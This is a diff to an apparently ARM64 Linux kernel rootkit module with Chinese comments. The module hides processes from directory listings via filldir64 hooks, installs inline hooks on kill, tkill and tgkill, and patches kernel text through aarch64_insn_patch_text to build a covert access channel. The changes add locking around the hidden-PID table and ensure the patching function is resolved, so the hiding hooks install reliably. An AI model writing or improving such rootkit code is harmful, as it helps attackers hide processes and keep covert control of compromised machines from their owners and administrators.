@@ -954,12 +954,20 @@ static atomic64_t n_hidepro;
 
 static bool pid_in_table(pid_t pid)
 {
+	unsigned long fl;
+	bool hit = false;
 	int i;
 
+	/* 写侧在 prctl 里用 spin_lock_irqsave，读侧（filldir 上下文）也得加锁，
+	 * 否则 64 位读在 32 位写的中途被撕裂 */
+	spin_lock_irqsave(&hide_lock, fl);
 	for (i = 0; i < hide_pid_cnt; i++)
-		if (hide_pids[i] == pid)
-			return true;
-	return false;
+		if (hide_pids[i] == pid) {
+			hit = true;
+			break;
+		}
+	spin_unlock_irqrestore(&hide_lock, fl);
+	return hit;
 }
 
 static long m_status(unsigned long uarg)
@@ -985,7 +993,13 @@ static long m_status(unsigned long uarg)
 	st.n_hidepro = atomic64_read(&n_hidepro);
 	st.ihook_cnt = (ih_kill.installed ? 1u : 0u) + (ih_tkill.installed ? 1u : 0u) +
 		       (ih_tgkill.installed ? 1u : 0u) + (ih_attr.installed ? 1u : 0u);
-	st.hide_pids = (u32)hide_pid_cnt;
+	{
+		unsigned long fl;
+
+		spin_lock_irqsave(&hide_lock, fl);
+		st.hide_pids = (u32)hide_pid_cnt;
+		spin_unlock_irqrestore(&hide_lock, fl);
+	}
 	if (copy_to_user((void __user *)uarg, &st, sizeof(st)))
 		return -EFAULT;
 	return 0;
@@ -1147,6 +1161,10 @@ static int __init mymod_init(void)
 	 * 里看不到它，也没有单步异常的时序。装不上的才退回 kprobe。
 	 */
 	r11 = register_kprobe(&kp_unix);
+	/* 补丁函数不管开不开 ihook 都要先拿到 —— prctl / filldir64 也靠它，
+	 * 只在 ihook_init() 里找的话，on_ihook=0 时这两个永远装不上 */
+	if (!ih_patch_arr)
+		ih_patch_arr = (ih_patch_arr_fn)ih_lookup("aarch64_insn_patch_text");
 	if (on_ihook)
 		ihook_init();
 	/* 访问通道 + 进程隐藏：都靠 inline hook（kprobe 拦不住"什么都不写"） */
